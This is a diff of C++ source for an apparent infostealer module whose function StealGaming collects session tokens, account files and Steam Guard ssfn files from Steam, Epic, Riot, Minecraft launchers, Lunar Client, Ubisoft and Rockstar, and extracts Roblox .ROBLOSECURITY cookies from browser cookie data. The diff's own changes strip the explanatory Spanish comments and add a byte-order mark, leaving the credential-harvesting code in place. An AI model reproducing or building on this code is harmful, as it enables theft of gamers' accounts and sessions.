@@ -1,4 +1,4 @@
-#include "gaming.h"
+﻿#include "gaming.h"
 #include "minijson.h"
 #include "../utils/str.h"
 #include <windows.h>
@@ -103,7 +103,7 @@ static void GFile(GCtx& c, const std::string& full, const std::string& rel, long
     if (!GRead(full, b, kMaxFile) || b.empty()) return;
     GAddFile(c, rel, std::move(b), counter);
 }
-// barre un dir (no recursivo salvo flag) filtrando por extensiones; "" = todas
+
 static void GDir(GCtx& c, const std::string& dir, const std::string& zipPre,
                  bool recursive, int maxFiles, const char** exts, int nexts, long& counter) {
     if (!GIsDir(dir)) return;
@@ -154,7 +154,7 @@ static void GAccount(GCtx& c, const std::string& a) {
     auto& v = c.o->accounts;
     if (std::find(v.begin(), v.end(), t) == v.end() && v.size() < 24) v.push_back(t);
 }
-// lineas con sesion en texto (vdf/yaml/json/ini)
+
 static void GScanSessions(GCtx& c, const std::string& tag, const std::vector<uint8_t>& b) {
     if ((int)c.o->sessions.size() / 80 >= kMaxSessions) return;
     if (!IsText(b) || b.empty()) return;
@@ -174,13 +174,13 @@ static void GScanSessions(GCtx& c, const std::string& tag, const std::vector<uin
         if (!hit) continue;
         ln = GClean(ln);
         if (ln.size() > 220) ln.resize(220);
-        // evita volcar blobs gigantes: corta valores >120 chars
+
         c.o->sessions += "[" + tag + "] " + ln + "\n";
         got++;
     }
 }
 
-// ---- Lunar Client moderno (launcher Electron, sin accounts.json) ----
+
 static bool HasKw(const std::string& low) {
     return low.find("token") != std::string::npos ||
            low.find("session") != std::string::npos ||
@@ -192,7 +192,7 @@ static bool HasKw(const std::string& low) {
            low.find("login") != std::string::npos ||
            low.find("account") != std::string::npos;
 }
-// concatena .ldb/.log de un leveldb; solo guarda si hay keywords de sesion
+
 static void LunarDb(GCtx& c, const std::string& dir, const std::string& zipName,
                     long& counter, int maxF) {
     if (!GIsDir(dir)) return;
@@ -264,7 +264,7 @@ static void LunarAccounts(GCtx& c, const std::string& jsFile) {
 }
 
 static std::string SteamRoot() {
-    // 1) registro Valve\Steam\SteamPath
+
     HKEY h = nullptr;
     if (RegOpenKeyExW(HKEY_CURRENT_USER, L"Software\\Valve\\Steam", 0, KEY_READ, &h)
         == ERROR_SUCCESS) {
@@ -281,7 +281,7 @@ static std::string SteamRoot() {
             RegCloseKey(h);
         }
     }
-    // 2) defaults
+
     std::string pf86 = GEnv(L"ProgramFiles(x86)");
     std::string pf64 = GEnv(L"ProgramFiles");
     const std::string c1 = pf86.empty() ? "" : pf86 + "\\Steam";
@@ -292,7 +292,7 @@ static std::string SteamRoot() {
 }
 
 static void SteamUsers(const std::string& vdf, GCtx& c) {
-    // "AccountName"\t\t"nombre" (hasta 8)
+
     std::ifstream f(vdf, std::ios::binary);
     if (!f) return;
     std::string s((std::istreambuf_iterator<char>(f)), std::istreambuf_iterator<char>());
@@ -320,7 +320,7 @@ GamingOut StealGaming(const BrowserOut* brow) {
         std::string home = GEnv(L"USERPROFILE");
         static const char* kTxt[] = {".json",".ini",".yaml",".yml",".txt",".vdf",".config",".dat"};
 
-        // ---- Steam ----
+
         {
             std::string st = SteamRoot();
             if (!st.empty()) {
@@ -333,7 +333,7 @@ GamingOut StealGaming(const BrowserOut* brow) {
                         GScanSessions(c, "steam", b);
                 }
                 GFile(c, st + "\\config\\config.vdf", "Gaming/Steam/config.vdf", o.nsteam);
-                // ssfn* (Steam Guard machine auth)
+
                 std::error_code ec;
                 fs::directory_iterator it(st, ec);
                 int n = 0;
@@ -350,7 +350,7 @@ GamingOut StealGaming(const BrowserOut* brow) {
                 }
             }
         }
-        // ---- Epic ----
+
         if (!local.empty()) {
             std::string sv = local + "\\EpicGamesLauncher\\Saved";
             if (GIsDir(sv)) {
@@ -359,7 +359,7 @@ GamingOut StealGaming(const BrowserOut* brow) {
                      kTxt, 8, o.nepic);
             }
         }
-        // ---- Riot ----
+
         if (!local.empty()) {
             std::string rc = local + "\\Riot Games\\Riot Client";
             if (GIsDir(rc)) {
@@ -378,7 +378,7 @@ GamingOut StealGaming(const BrowserOut* brow) {
                 }
             }
         }
-        // ---- Minecraft vanilla + TLauncher ----
+
         if (!appdata.empty()) {
             std::string mc = appdata + "\\.minecraft";
             const char* fns[] = {"launcher_accounts.json", "launcher_profiles.json",
@@ -386,7 +386,7 @@ GamingOut StealGaming(const BrowserOut* brow) {
                                  "usercache.json"};
             for (auto fn : fns)
                 GFile(c, mc + "\\" + fn, std::string("Gaming/Minecraft/") + fn, o.nmc);
-            // nombres de perfiles MSA para el preview
+
             std::string la = mc + "\\launcher_accounts.json";
             if (GHasFile(la)) {
                 std::ifstream f(la, std::ios::binary);
@@ -417,7 +417,7 @@ GamingOut StealGaming(const BrowserOut* brow) {
                                       std::vector<uint8_t>(s.begin(), s.end()));
                 }
             }
-            // launchers alternativos
+
             GFile(c, appdata + "\\PrismLauncher\\accounts.json",
                   "Gaming/Minecraft/Prism_accounts.json", o.nmc);
             GFile(c, appdata + "\\PolyMC\\accounts.json",
@@ -433,8 +433,8 @@ GamingOut StealGaming(const BrowserOut* brow) {
             GDir(c, appdata + "\\.essential", "Gaming/Minecraft/Essential", false, 6,
                  kTxt, 8, o.nmc);
         }
-        // Lunar Client moderno: sin accounts.json; sesion en launcher Electron
-        // (%APPDATA%\lunarclient) + settings (%USERPROFILE%\.lunarclient)
+
+
         if (!home.empty()) {
             std::string lhome = home + "\\.lunarclient";
             GFile(c, lhome + "\\accounts_state.json",
@@ -472,7 +472,7 @@ GamingOut StealGaming(const BrowserOut* brow) {
                 }
             }
         }
-        // ---- Ubisoft / GOG / Battle.net / EA / Rockstar (best effort) ----
+
         if (!local.empty()) {
             std::string ub = local + "\\Ubisoft Game Launcher";
             GFile(c, ub + "\\settings.yml", "Gaming/Ubisoft/settings.yml", o.nother);
@@ -495,7 +495,7 @@ GamingOut StealGaming(const BrowserOut* brow) {
             GDir(c, home + "\\Documents\\Rockstar Games\\Social Club",
                  "Gaming/Rockstar", false, 8, kTxt, 8, o.nother);
         }
-        // ---- Roblox: .ROBLOSECURITY desde cookies de browsers ----
+
         if (brow) {
             for (auto& b : brow->items) {
                 const std::string& ck = b.cookies;
@@ -506,7 +506,7 @@ GamingOut StealGaming(const BrowserOut* brow) {
                                                               : ck.substr(i, j - i);
                     i = (j == std::string::npos) ? ck.size() : j + 1;
                     if (ln.find("ROBLOSECURITY") == std::string::npos) continue;
-                    // Netscape: host TAB ... TAB name TAB value
+
                     std::vector<std::string> flds;
                     size_t a = 0;
                     while (a <= ln.size()) {
